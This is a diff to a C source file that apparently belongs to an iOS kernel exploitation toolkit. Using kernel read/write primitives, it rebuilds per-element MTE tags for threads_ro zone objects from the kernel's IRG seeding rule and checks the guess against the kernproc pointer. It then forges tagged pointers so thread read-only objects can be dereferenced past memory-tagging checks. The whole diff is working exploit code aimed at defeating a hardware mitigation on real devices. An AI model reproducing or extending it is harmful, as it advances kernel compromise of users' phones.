@@ -4684,6 +4684,73 @@ static uint64_t rc_canonical_from_raw44(uint64_t v) {
 // 0xf0), so guessing 0x5 converts a soft failure into a kernel
 // tag-check panic. The canonical page is separately seeded via
 // kread_note_ro_object at the call sites for the gate.
+// ---- tro-tag via zone IRG model (24A446) ----
+// zone_page_init (fe000ad6c604) tags every threads_ro element at
+// page-init: tag = IRG(elemVA, seed), seed = 0xd555 when
+// (elemsPerPage - elemIdx) is even else 0xaaab (loop fe000ad6cf38).
+// There is NO single zone tag: each tro element carries its own
+// IRG product, so the tagged-form deref computes the tag per
+// pointer once rc_learn_tro_tag validates (addr-form, seed-rule)
+// against the kernproc proc_ro sample. Until armed, PAC-signed
+// t_tro derefs stay fail-closed (a wrong-tag read PANICS the
+// kernel, so trial-and-error on device is never safe).
+static int g_rc_tro_irg_form = 0;   // 0 = physmap VA, 1 = wide VA (tag bits zeroed)
+static int g_rc_tro_irg_rule = 0;   // 0 = parity, 1 = fixed 0xaaab, 2 = fixed 0xd555
+static bool g_rc_tro_irg_armed = false;
+
+static uint64_t rc_irg_seed_for(int rule, uint32_t epp, uint64_t elemIdx) {
+    switch (rule) {
+        case 1: return 0xaaabULL;
+        case 2: return 0xd555ULL;
+        default: return (((epp - (uint32_t)elemIdx) & 1) ? 0xaaabULL : 0xd555ULL);
+    }
+}
+
+// PT-walk PA for a canonical VA, 32-entry direct-mapped page cache
+// (thread walks revisit pages; IRG itself is free).
+static uint64_t g_rc_pa_page_cache[32];
+static uint64_t g_rc_pa_val_cache[32];
+static bool rc_pa_for_canon(uint64_t canonVA, uint64_t *paOut) {
+    if (!canonVA || !paOut) return false;
+    uint64_t page = canonVA & ~0x3fffULL;
+    uint64_t slot = (page >> 14) & 31ULL;
+    if (g_rc_pa_page_cache[slot] == page) {
+        *paOut = g_rc_pa_val_cache[slot] | (canonVA & 0x3fffULL);
+        return true;
+    }
+    uint64_t pa = 0;
+    if (!krw_va_to_pa_pub(page, &pa)) return false;
+    pa &= ~0x3fffULL;
+    g_rc_pa_page_cache[slot] = page;
+    g_rc_pa_val_cache[slot] = pa;
+    *paOut = pa | (canonVA & 0x3fffULL);
+    return true;
+}
+
+static bool rc_irg_tag_at(int form, int rule, uint64_t canonVA, uint64_t elemPA,
+                          uint32_t elemsize, uint32_t hdr, uint32_t epp,
+                          uint8_t *tagOut) {
+    if (!tagOut || !elemsize || !epp) return false;
+    uint64_t off = elemPA & 0x3fffULL;
+    if (off < hdr) return false;
+    if (((off - hdr) % elemsize) != 0) return false;  // not element-aligned
+    uint64_t idx = (off - hdr) / elemsize;
+    if (idx >= epp) return false;
+    uint64_t addr = (form == 1) ? (canonVA & ~0x0f00000000000000ULL)
+                                : (krw_physmap_base() + elemPA);
+    return krw_irg_compute(addr, rc_irg_seed_for(rule, epp, idx), tagOut);
+}
+
+static bool rc_tro_tag_for_canon(uint64_t canon, uint8_t *tagOut) {
+    if (!g_rc_tro_irg_armed || !krw_tro_zone_elemsize || !krw_tro_zone_epp)
+        return false;
+    uint64_t pa = 0;
+    if (!rc_pa_for_canon(canon, &pa)) return false;
+    return rc_irg_tag_at(g_rc_tro_irg_form, g_rc_tro_irg_rule, canon, pa,
+                         krw_tro_zone_elemsize, krw_tro_zone_hdr,
+                         krw_tro_zone_epp, tagOut);
+}
+
 static uint64_t rc_tro_tagged_from_raw(uint64_t v) {
     uint64_t canon = rc_canonical_from_raw44(v);
     if (!canon)
@@ -4696,6 +4763,19 @@ static uint64_t rc_tro_tagged_from_raw(uint64_t v) {
     // not the MTE tag (kernel transforms on deref). Trusting it
     // panics; only the learned zone tag (or canonical) is safe.
     if (topByte != 0xffULL) {
+        if (g_rc_tro_irg_armed) {
+            uint8_t irgTag = 0;
+            if (rc_tro_tag_for_canon(canon, &irgTag))
+                return (canon & ~0x0f00000000000000ULL) | ((uint64_t)irgTag << 56);
+            static int loggedIrFail = 0;
+            if (!loggedIrFail) {
+                loggedIrFail = 1;
+                printf("[RC] tro IRG tag compute failed for canon=%#llx; refusing deref\n",
+                       (unsigned long long)canon);
+                fflush(stdout);
+            }
+            return 0;
+        }
         if (!krw_tro_tag_known) {
             static int loggedUnknown = 0;
             if (!loggedUnknown) {
@@ -4712,40 +4792,101 @@ static uint64_t rc_tro_tagged_from_raw(uint64_t v) {
     return (canon & ~0x0f00000000000000ULL) | (tag << 56);
 }
 
-// Establish the thread_ro zone tag for this boot -- currently by
-// collecting the diagnostics that identify it deterministically:
-// PT-walk dummy tro VA -> PA (logged), SPTM slot dump
-// (krw_tag_probe, slots only), and zone struct dumps
-// (krw_zone_probe). The previous freelist-tally method read the
-// tro page through the physical aperture assuming no tag check;
-// device evidence (tag fault FAR 0xfffffdf0548b8000, expected tag
-// 0xf0) shows aperture VAs are tag-checked too, so that read
-// panics on tagged heap pages and has been removed. Until the
-// zone tag field/derivation is identified from the dumps and
-// wired in here (setting krw_tro_tag_known), PAC-signed t_tro
-// derefs refuse softly instead of guessing a tag.
+// Establish the tro tag for this boot via the zone IRG model:
+// validate (addr-form, seed-rule) against the kernproc proc_ro
+// sample (plain stored pointer in the kernproc global; its
+// bits59:56 nibble is the element's granule tag), then arm the
+// per-pointer IRG computation in rc_tro_tagged_from_raw. IRG is a
+// pure register computation (krw_irg_compute, SIGILL-guarded), so
+// the whole validation is panic-free: combos that miss simply do
+// not arm, and PAC-signed derefs remain fail-closed. Diagnostics
+// (zoneprobe params, SPTM slots) are collected one-shot as before.
 static uint32_t rc_learn_tro_tag(uint64_t canonTro)
 {
     static int tried = 0;
     if (tried) return krw_tro_tag_learned;
     tried = 1;
+    krw_zone_probe();   // one-shot: captures tro/proc/thread zone params
+    krw_tag_probe(0);   // one-shot: SPTM slots
     if (!canonTro) return 0;
-    uint64_t pageCanon = canonTro & ~0x3fffULL;
-    uint64_t pa = 0;
-    if (!krw_va_to_pa_pub(pageCanon, &pa)) {
-        printf("[RC] tro tag learn: va_to_pa failed for %#llx (tag unknown; collecting zone/slot diagnostics)\n",
-               (unsigned long long)pageCanon);
+    if (!krw_tro_zone_elemsize || !krw_tro_zone_epp) {
+        printf("[RC] tro tag learn: threads_ro params missing (elem=%u epp=%u); fail-closed\n",
+               krw_tro_zone_elemsize, krw_tro_zone_epp);
         fflush(stdout);
-        krw_tag_probe(0);
-        krw_zone_probe();
         return 0;
     }
-    printf("[RC] tro tag learn: tro PA=%#llx (tag unknown until zone tag field identified; collecting diagnostics)\n",
-           (unsigned long long)pa);
+    if (!krw_physmap_ensure()) {
+        printf("[RC] tro tag learn: physmap base unavailable; fail-closed\n");
+        fflush(stdout);
+        return 0;
+    }
+    uint64_t troPA = 0;
+    if (!rc_pa_for_canon(canonTro, &troPA)) {
+        printf("[RC] tro tag learn: va_to_pa failed for %#llx; fail-closed\n",
+               (unsigned long long)canonTro);
+        fflush(stdout);
+        return 0;
+    }
+    printf("[RC] tro tag learn: canon=%#llx pa=%#llx physbase=%#llx troElem=%u hdr=%u epp=%u procElem=%u hdr=%u epp=%u\n",
+           (unsigned long long)canonTro, (unsigned long long)troPA,
+           (unsigned long long)krw_physmap_base(),
+           krw_tro_zone_elemsize, krw_tro_zone_hdr, krw_tro_zone_epp,
+           krw_proc_zone_elemsize, krw_proc_zone_hdr, krw_proc_zone_epp);
     fflush(stdout);
-    krw_tag_probe(pa);  // one-shot: SPTM slots (no candidate PA reads)
-    krw_zone_probe();   // one-shot: zone structs (idx-first, RO-seeded)
-    return 0;
+
+    // Validation sample: kernproc (proc_ro element) raw stored ptr.
+    uint64_t kg = terminus_backend_kernproc_global();
+    uint64_t rawP = kg ? kread64(kg) : 0;
+    uint8_t wantTag = (uint8_t)((rawP >> 56) & 0xfULL);
+    uint64_t canonP = rawP ? rc_canonical_from_raw44(rawP) : 0;
+    uint64_t paP = 0;
+    bool sampleOk = rawP && wantTag && canonP && krw_proc_zone_elemsize &&
+                    krw_proc_zone_epp && rc_pa_for_canon(canonP, &paP);
+    printf("[RC] tro tag learn: sample kernproc raw=%#llx wantTag=%u canon=%#llx pa=%#llx ok=%d\n",
+           (unsigned long long)rawP, wantTag, (unsigned long long)canonP,
+           (unsigned long long)paP, (int)sampleOk);
+    fflush(stdout);
+    if (!sampleOk) {
+        printf("[RC] tro tag learn: no valid sample; fail-closed (no arm)\n");
+        fflush(stdout);
+        return 0;
+    }
+
+    int bestForm = -1, bestRule = -1, nMatch = 0;
+    for (int form = 0; form < 2; form++) {
+        for (int rule = 0; rule < 3; rule++) {
+            uint8_t t = 0xff;
+            bool ok = rc_irg_tag_at(form, rule, canonP, paP,
+                                    krw_proc_zone_elemsize, krw_proc_zone_hdr,
+                                    krw_proc_zone_epp, &t);
+            printf("[RC] tro tag learn: form=%d (%s) rule=%d -> %s\n",
+                   form, form == 0 ? "physVA" : "wideVA", rule,
+                   ok ? (t == wantTag ? "MATCH" : "miss") : "n/a");
+            fflush(stdout);
+            if (ok && t == wantTag) { nMatch++; bestForm = form; bestRule = rule; }
+        }
+    }
+    if (nMatch != 1) {
+        printf("[RC] tro tag learn: %d (form,rule) matches (need exactly 1); NOT arming, fail-closed\n",
+               nMatch);
+        fflush(stdout);
+        return 0;
+    }
+    g_rc_tro_irg_form = bestForm;
+    g_rc_tro_irg_rule = bestRule;
+    g_rc_tro_irg_armed = true;
+    uint8_t tt = 0;
+    if (rc_tro_tag_for_canon(canonTro, &tt)) {
+        krw_tro_tag_known = true;
+        krw_tro_tag_learned = tt;
+        printf("[RC] tro tag learn: ARMED form=%d rule=%d dummyTroTag=%u (per-element IRG)\n",
+               bestForm, bestRule, tt);
+    } else {
+        g_rc_tro_irg_armed = false;
+        printf("[RC] tro tag learn: armed but dummy tro tag compute failed; disarmed, fail-closed\n");
+    }
+    fflush(stdout);
+    return krw_tro_tag_learned;
 }
 
 static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
